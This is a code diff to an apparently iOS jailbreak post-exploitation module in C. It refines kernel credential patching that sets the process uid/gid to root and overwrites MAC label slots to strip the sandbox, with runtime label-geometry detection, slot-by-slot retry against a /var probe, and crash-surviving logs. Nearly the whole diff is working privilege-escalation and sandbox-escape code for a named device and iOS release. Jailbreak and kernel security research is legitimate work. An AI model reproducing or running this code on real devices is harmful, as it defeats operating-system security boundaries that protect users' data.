@@ -9,6 +9,7 @@
 #include <stdio.h>
 #include <stdlib.h>
 #include <string.h>
+#include <sys/stat.h>
 #include <sys/sysctl.h>
 #include <sys/types.h>
 #include <sys/utsname.h>
@@ -438,9 +439,15 @@ uint64_t task_get_ipc_port_kobject(uint64_t task, mach_port_t port)
 //  2. The socket transport always performs a 32-byte kernel access, even when
 //     the caller asks for 8 bytes: early_kreadbuf()/early_kwritebuf() only
 //     realign the window when a *page* boundary would be crossed. An 8-byte
-//     write at label+0x10 therefore read-modify-wrote 32 bytes starting there,
-//     and the upper half landed in the neighbouring MAC-label zone element,
-//     corrupting another object. Every access below is clamped to the object
+//     write therefore read-modify-wrote 32 bytes starting at the requested
+//     address, and the upper half landed in the neighbouring zone element,
+//     corrupting another object. Confirmed on iPhone10,5 / iOS 16.7.16:
+//       zone bound checks: buffer 0xffffffdddd2c9890 of length 32 overflows
+//       object 0xffffffdddd2c9810 of size 144 in zone 0xfffffff0251e43c0[cred]
+//     which also shows the real geometry: the cred element is 0x90, cr_label at
+//     0x78 points at cred+0x80 (an embedded 16-byte mac_label), so slot 1 at
+//     label+0x10 = cred+0x90 is outside the credential entirely and belongs to
+//     the next zone element. That is why this build writes slot 0. Every access below is clamped to the object
 //     that owns it, so a 4- or 8-byte field write never spills.
 //
 //  3. Writes were gated behind g_ppl_bypass_ready, which nothing ever set. The
@@ -469,7 +476,11 @@ extern int csops(pid_t pid, unsigned int ops, void *usraddr, size_t usrsz);
 // csflags field by value instead of trusting a table offset.
 #define CSFLAGS_COMPARE_MASK       (0x4u | 0x100u | 0x200u | 0x800u | 0x1000u)
 
+// Read at least this much of the credential: cr_label sits at 0x78. The real
+// zone element is discovered at runtime (see resolve_label_geometry), never
+// assumed, so a kernel that grew the struct cannot make these writes spill.
 #define UCRED_SIZE                 0x80
+#define UCRED_MAX_SIZE             0x100
 #define UCRED_OFF_UID              0x18
 #define UCRED_OFF_RUID             0x1c
 #define UCRED_OFF_SVUID            0x20
@@ -478,10 +489,23 @@ extern int csops(pid_t pid, unsigned int ops, void *usraddr, size_t usrsz);
 #define UCRED_OFF_SVGID            0x6c
 #define UCRED_OFF_LABEL            0x78
 
-// The MAC label zone element is 0x20 bytes: slot 0 at +0x08, slot 1 at +0x10.
-// Both the read and the write of a slot are bounded by this span.
+// Two different label geometries exist across the supported kernels and the
+// slot count follows from which one is in use, so nothing here is hardcoded per
+// device:
+//
+//   embedded  cr_label points at a mac_label stored in the tail of the
+//             credential itself. Only ml_flags (8) + ml_sle[0] (8) = 0x10 bytes
+//             exist, so slot 0 is the only writable slot.
+//   separate  cr_label points at its own mac_label_zone element of 0x20 bytes
+//             (ml_flags + three slots), which is what Dopamine's arm64e path
+//             uses.
+//
+// Slot i of a label lives at label + (i + 1) * 8 because ml_sle[] starts after
+// ml_flags.
 #define MAC_LABEL_OBJECT_SIZE      0x20
-#define MAC_LABEL_OFF_SANDBOX_SLOT 0x10
+#define MAC_LABEL_EMBEDDED_SIZE    0x10
+// A cr_label this close behind the credential start is the embedded variant.
+#define MAC_LABEL_EMBEDDED_LIMIT   0x100
 
 // Upper bounds used to keep a transport window inside the object being walked.
 // sizeof(struct socket) is under 0x300 on every supported release, proc is
@@ -494,9 +518,16 @@ static uint64_t g_krw_socket_kaddr = 0;
 static uint64_t g_krw_pcb_kaddr = 0;
 static uint64_t g_self_ucred = 0;
 static uint64_t g_self_label = 0;
+// Geometry of the label pointed to by g_self_label, resolved at runtime.
+static uint64_t g_label_owner = 0;      // object a label write must stay inside
+static size_t g_label_owner_size = 0;   // its size
+static size_t g_label_extent = 0;       // label bytes we are allowed to touch
+static int g_label_embedded = 0;
+static size_t g_cred_obj_span = UCRED_SIZE;  // discovered credential element
+static int g_label_slot_used = -1;
 static uint64_t g_self_proc = 0;
 static uint64_t g_self_proc_ro = 0;
-static uint8_t g_ucred_backup[UCRED_SIZE];
+static uint8_t g_ucred_backup[UCRED_MAX_SIZE];
 static uint64_t g_label_backup = 0;
 static uint32_t g_proc_svuid_backup = 0;
 static uint32_t g_proc_svgid_backup = 0;
@@ -559,6 +590,12 @@ void sword_support_set_krw_socket_pair(uint64_t socket_kaddr, uint64_t pcb_kaddr
         g_csflags_backup_valid = 0;
         g_self_ucred = 0;
         g_self_label = 0;
+        g_label_owner = 0;
+        g_label_owner_size = 0;
+        g_label_extent = 0;
+        g_label_embedded = 0;
+        g_label_slot_used = -1;
+        g_cred_obj_span = UCRED_SIZE;
         g_self_proc = 0;
         g_self_proc_ro = 0;
         g_have_post_backup = 0;
@@ -711,32 +748,74 @@ static int sword_write64_obj(uint64_t where, uint64_t value, uint64_t obj_base,
     return sword_kwrite_bounded(where, &value, sizeof(value), obj_base, obj_size);
 }
 
-// mac_label_set(), bounded version: Dopamine writes 8 bytes at
-// label + (slot + 1) * 8. The value -1 in slot 1 is what removes the sandbox
-// from the credential.
+// Where ml_sle[slot] sits inside a label.
+static size_t mac_label_slot_offset(int slot)
+{
+    return (size_t)(slot + 1) * sizeof(uint64_t);
+}
+
+// A slot is only reachable when the whole 8 bytes lie inside the label storage
+// that this kernel actually allocated for the credential.
+static int mac_label_slot_valid(int slot)
+{
+    if (slot < 0 || g_label_extent == 0) {
+        return 0;
+    }
+    return mac_label_slot_offset(slot) + sizeof(uint64_t) <= g_label_extent;
+}
+
+// Work out the label geometry from the credential and the pointer stored in it.
+// Nothing is keyed off a device model or an iOS build string: the distance from
+// the credential start to its label tells the two layouts apart, and the size of
+// the resulting object bounds every later write.
+static void resolve_label_geometry(uint64_t cred, uint64_t label,
+                                   char *report, size_t report_size)
+{
+    g_label_embedded = (label > cred) && (label - cred < MAC_LABEL_EMBEDDED_LIMIT);
+    if (g_label_embedded) {
+        g_label_owner = cred;
+        g_label_owner_size = (label - cred) + MAC_LABEL_EMBEDDED_SIZE;
+        g_label_extent = MAC_LABEL_EMBEDDED_SIZE;
+    } else {
+        g_label_owner = label;
+        g_label_owner_size = MAC_LABEL_OBJECT_SIZE;
+        g_label_extent = MAC_LABEL_OBJECT_SIZE;
+    }
+    // The credential element is at least as large as the label says it is, and
+    // never assumed bigger: every cred write is clamped to this.
+    g_cred_obj_span = g_label_embedded ? g_label_owner_size : UCRED_SIZE;
+    g_label_slot_used = -1;
+    report_append(report, report_size,
+                  "label %#llx is %s the credential (%#llx, +%#llx): object "
+                  "end %#llx (%lu bytes), %d writable slot(s).\n",
+                  (unsigned long long)label,
+                  g_label_embedded ? "embedded at the tail of" : "a separate object from",
+                  (unsigned long long)cred,
+                  (unsigned long long)(label - cred),
+                  (unsigned long long)(g_label_owner + g_label_owner_size),
+                  (unsigned long)g_label_owner_size,
+                  mac_label_slot_valid(2) ? 3 : (mac_label_slot_valid(1) ? 2 : 1));
+}
+
+// mac_label_set(), bounded version: writes 8 bytes at label + (slot + 1) * 8,
+// inside the object the label belongs to. The value -1 is what removes the
+// sandbox from the credential.
 static int sword_mac_label_set(uint64_t label, int slot, uint64_t value)
 {
-    if (slot < 0) {
+    if (!mac_label_slot_valid(slot)) {
         return -1;
     }
-    uint64_t offset = (uint64_t)(slot + 1) * sizeof(uint64_t);
-    if (offset + sizeof(uint64_t) > MAC_LABEL_OBJECT_SIZE) {
-        return -1;
-    }
-    return sword_write64_obj(label + offset, value, label, MAC_LABEL_OBJECT_SIZE);
+    return sword_write64_obj(label + mac_label_slot_offset(slot), value,
+                             g_label_owner, g_label_owner_size);
 }
 
 static int sword_mac_label_get(uint64_t label, int slot, uint64_t *value_out)
 {
-    if (!value_out || slot < 0) {
+    if (!value_out || !mac_label_slot_valid(slot)) {
         return -1;
     }
-    uint64_t offset = (uint64_t)(slot + 1) * sizeof(uint64_t);
-    if (offset + sizeof(uint64_t) > MAC_LABEL_OBJECT_SIZE) {
-        return -1;
-    }
-    return sword_read64_obj(label + offset, value_out, label,
-                            MAC_LABEL_OBJECT_SIZE);
+    return sword_read64_obj(label + mac_label_slot_offset(slot), value_out,
+                            g_label_owner, g_label_owner_size);
 }
 
 // ---------------------------------------------------------------------------
@@ -1056,6 +1135,7 @@ static int locate_self_credential(uint64_t *ucred_out, uint64_t *label_out,
 
     g_self_ucred = found_ucred;
     g_self_label = found_label;
+    resolve_label_geometry(found_ucred, found_label, report, report_size);
     if (ucred_out) *ucred_out = found_ucred;
     if (label_out) *label_out = found_label;
     if (cred_out) memcpy(cred_out, found_cred, UCRED_SIZE);
@@ -1125,6 +1205,43 @@ static int have_current_cs_platform_binary(void)
     return (csflags & CS_PLATFORM_BINARY_local) != 0;
 }
 
+// A kernel panic discards everything the app holds in memory, so each stage of
+// the escape is also written into the app's own Documents directory (file
+// sharing is enabled in App/Info.plist, so it can be read from the Files app
+// after the device reboots). This turns a reboot into evidence.
+static void persist_report(char *report, size_t report_size)
+{
+#if defined(__APPLE__)
+    char base[512];
+    size_t n = confstr(_CS_DARWIN_USER_DIR, base, sizeof(base));
+    int documents = n != 0 && n < sizeof(base);
+    if (!documents) {
+        n = confstr(_CS_DARWIN_USER_TEMP_DIR, base, sizeof(base));
+        if (n == 0 || n >= sizeof(base)) {
+            return;
+        }
+    }
+    strncat(base, documents ? "/Documents" : "/../Documents",
+            sizeof(base) - strlen(base) - 1);
+    mkdir(base, 0755);
+    char path[600];
+    snprintf(path, sizeof(path), "%s/swordlab-escape.log", base);
+    if (report && strstr(report, "escape log:") == NULL) {
+        report_append(report, report_size, "[escape log: %s]\n", path);
+    }
+    FILE *fp = fopen(path, "w");
+    if (!fp) {
+        return;
+    }
+    fwrite(report, 1, strlen(report), fp);
+    fflush(fp);
+    fclose(fp);
+#else
+    (void)report;
+    (void)report_size;
+#endif
+}
+
 int sword_post_inspect_self(char *report, size_t report_size)
 {
     if (!report || report_size == 0) {
@@ -1145,6 +1262,7 @@ int sword_post_inspect_self(char *report, size_t report_size)
 
     report_append(report, report_size, "/var readable: %s\n",
                   can_list_var() ? "yes" : "no");
+    persist_report(report, report_size);
     return 0;
 }
 
@@ -1197,7 +1315,7 @@ static int write_self_credentials(char *report, size_t report_size)
 {
     uint8_t updated[UCRED_SIZE];
     if (sword_kread_bounded(g_self_ucred, updated, UCRED_SIZE, g_self_ucred,
-                            UCRED_SIZE) != 0) {
+                            g_cred_obj_span) != 0) {
         report_append(report, report_size, "ucred read failed.\n");
         return -1;
     }
@@ -1223,7 +1341,7 @@ static int write_self_credentials(char *report, size_t report_size)
     };
 
     for (size_t i = 0; i < sizeof(fields) / sizeof(fields[0]); i++) {
-        if (write_zero_confirmed(g_self_ucred, fields[i].offset, UCRED_SIZE,
+        if (write_zero_confirmed(g_self_ucred, fields[i].offset, g_cred_obj_span,
                                  fields[i].expected, fields[i].name, NULL,
                                  report, report_size) != 0) {
             return -1;
@@ -1251,39 +1369,104 @@ static int write_self_credentials(char *report, size_t report_size)
     return 0;
 }
 
+// Clear the sandbox label. Which slot holds the sandbox depends on the label
+// geometry, so the slots that fit inside the label are tried one at a time and
+// each attempt is judged by the same filesystem probe Dopamine uses
+// (contentsOfDirectoryAtPath:@"/var"). A slot that did not unsandbox is written
+// back before the next one is tried, so a wrong guess costs a retry instead of a
+// reboot.
 static int clear_sandbox_label(char *report, size_t report_size)
 {
     if (!g_self_label) {
         report_append(report, report_size, "No MAC label address.\n");
         return -1;
     }
-    uint64_t previous = 0;
-    if (sword_mac_label_get(g_self_label, 1, &previous) != 0) {
+    if (!mac_label_slot_valid(0)) {
         report_append(report, report_size,
-                      "MAC label slot 1 read failed at %#llx.\n",
-                      (unsigned long long)g_self_label);
-        return -1;
-    }
-    g_label_backup = previous;
-
-    if (sword_mac_label_set(g_self_label, 1, (uint64_t)-1) != 0) {
-        report_append(report, report_size,
-                      "MAC label slot 1 write failed at %#llx.\n",
+                      "Label geometry unresolved at %#llx; refusing to write.\n",
                       (unsigned long long)g_self_label);
         return -1;
     }
 
-    uint64_t readback = 0;
-    sword_mac_label_get(g_self_label, 1, &readback);
-    if (readback != (uint64_t)-1) {
-        report_append(report, report_size,
-                      "MAC label slot 1 read back %#llx instead of -1.\n",
-                      (unsigned long long)readback);
-        return -1;
+    // Dopamine writes slot 0 for !host_is_arm64e() and slot 1 on arm64e, so the
+    // geometry picks the order: an embedded label only has slot 0 anyway.
+    int order[4];
+    int count = 0;
+    int preferred = g_label_embedded ? 0 : 1;
+    order[count++] = preferred;
+    for (int slot = 0; slot < 4 && count < 4; slot++) {
+        if (slot != preferred && mac_label_slot_valid(slot)) {
+            order[count++] = slot;
+        }
     }
-    report_append(report, report_size, "MAC label slot 1: %#llx -> %#llx\n",
-                  (unsigned long long)previous, (unsigned long long)readback);
-    return 0;
+
+    // Both "no policy applies" encodings are tried. Dopamine's own comment in
+    // libjailbreak/src/kernel.c says 0 and -1 are the same thing depending on the
+    // release ("On 15.0 - 15.1.1, 0 is the equivalent of -1 on 15.2+"), so which
+    // one a given kernel expects is not knowable from a table.
+    const uint64_t values[] = { (uint64_t)-1, 0 };
+
+    for (int i = 0; i < count; i++) {
+      int slot = order[i];
+      for (size_t v = 0; v < sizeof(values) / sizeof(values[0]); v++) {
+      uint64_t want = values[v];
+      uint64_t previous = 0;
+      if (sword_mac_label_get(g_self_label, slot, &previous) != 0) {
+        report_append(report, report_size,
+                      "MAC label slot %d read failed at %#llx.\n", slot,
+                      (unsigned long long)g_self_label);
+        break;
+      }
+      if (previous == want) {
+        continue;  /* already set this way, nothing to learn from it */
+      }
+      report_append(report, report_size,
+                    "attempting MAC label slot %d = %#llx at %#llx "
+                    "(window [%#llx, %#llx), object end %#llx).\n", slot,
+                    (unsigned long long)want,
+                    (unsigned long long)(g_self_label + mac_label_slot_offset(slot)),
+                    (unsigned long long)g_label_owner,
+                    (unsigned long long)(g_label_owner + g_label_owner_size),
+                    (unsigned long long)(g_label_owner + g_label_owner_size));
+      persist_report(report, report_size);
+      if (sword_mac_label_set(g_self_label, slot, want) != 0) {
+        report_append(report, report_size,
+                      "MAC label slot %d write failed at %#llx (the 32-byte "
+                      "transport window would leave the object).\n", slot,
+                      (unsigned long long)g_self_label);
+        break;
+      }
+      uint64_t readback = 0;
+      sword_mac_label_get(g_self_label, slot, &readback);
+      if (readback != want) {
+        report_append(report, report_size,
+                      "MAC label slot %d read back %#llx instead of %#llx.\n",
+                      slot, (unsigned long long)readback,
+                      (unsigned long long)want);
+        continue;
+      }
+      if (!can_list_var()) {
+        report_append(report, report_size,
+                      "MAC label slot %d = %#llx landed but /var is still "
+                      "denied; reverting.\n", slot, (unsigned long long)want);
+        sword_mac_label_set(g_self_label, slot, previous);
+        persist_report(report, report_size);
+        continue;
+      }
+      g_label_backup = previous;
+      g_label_slot_used = slot;
+      report_append(report, report_size,
+                    "MAC label slot %d: %#llx -> %#llx, /var readable.\n", slot,
+                    (unsigned long long)previous, (unsigned long long)want);
+      return 0;
+      }
+    }
+    persist_report(report, report_size);
+    report_append(report, report_size,
+                  "No MAC label slot inside the credential removed the sandbox. "
+                  "The sandbox is held somewhere other than this label (policy "
+                  "list or the profile itself), so no further write was tried.\n");
+    return -1;
 }
 
 // Locate proc_ro->csflags by matching the flags csops() reports for this
@@ -1392,7 +1575,7 @@ static int restore_ucred_fields(char *report, size_t report_size)
         uint64_t off = offsets[i];
         uint32_t value = read_le32(g_ucred_backup + off);
         if (sword_write32_obj(g_self_ucred + off, value, g_self_ucred,
-                              UCRED_SIZE) != 0) {
+                              g_cred_obj_span) != 0) {
             failures++;
         }
     }
@@ -1421,12 +1604,15 @@ static void restore_label(char *report, size_t report_size)
     if (!g_self_label) {
         return;
     }
-    if (sword_write64_obj(g_self_label + MAC_LABEL_OFF_SANDBOX_SLOT,
-                          g_label_backup, g_self_label,
-                          MAC_LABEL_OBJECT_SIZE) != 0) {
-        report_append(report, report_size,
-                      "Failed to restore the original MAC label slot.\n");
+    if (g_label_slot_used < 0) {
+        return;
     }
+    if (sword_mac_label_set(g_self_label, g_label_slot_used, g_label_backup) != 0) {
+        report_append(report, report_size,
+                      "Failed to restore MAC label slot %d.\n",
+                      g_label_slot_used);
+    }
+    g_label_slot_used = -1;
 }
 
 int sword_post_unsandbox_self(char *report, size_t report_size)
@@ -1452,8 +1638,12 @@ int sword_post_unsandbox_self(char *report, size_t report_size)
     }
 
     if (locate_self_credential(NULL, NULL, NULL, report, report_size) != 0) {
+        persist_report(report, report_size);
         return -3;
     }
+    // Written before any mutation: if the next stage panics, this is the state
+    // the device was left in.
+    persist_report(report, report_size);
 
     if (write_self_credentials(report, report_size) != 0) {
         report_append(report, report_size, "Restoring credential.\n");
@@ -1474,6 +1664,7 @@ int sword_post_unsandbox_self(char *report, size_t report_size)
     report_append(report, report_size, "root ids: uid=%u gid=%u\n", getuid(),
                   getgid());
 
+    persist_report(report, report_size);
     if (clear_sandbox_label(report, report_size) != 0) {
         report_append(report, report_size,
                       "Sandbox label could not be cleared; restoring ucred.\n");
@@ -1508,7 +1699,8 @@ int sword_post_unsandbox_self(char *report, size_t report_size)
     }
 
     report_append(report, report_size,
-                  "UNSANDBOX OK: uid=0, /var writable, MAC label slot 1 = -1.\n");
+                  "UNSANDBOX OK: uid=0, /var writable, MAC label slot %d = -1.\n",
+                  g_label_slot_used);
     return 0;
 }
 
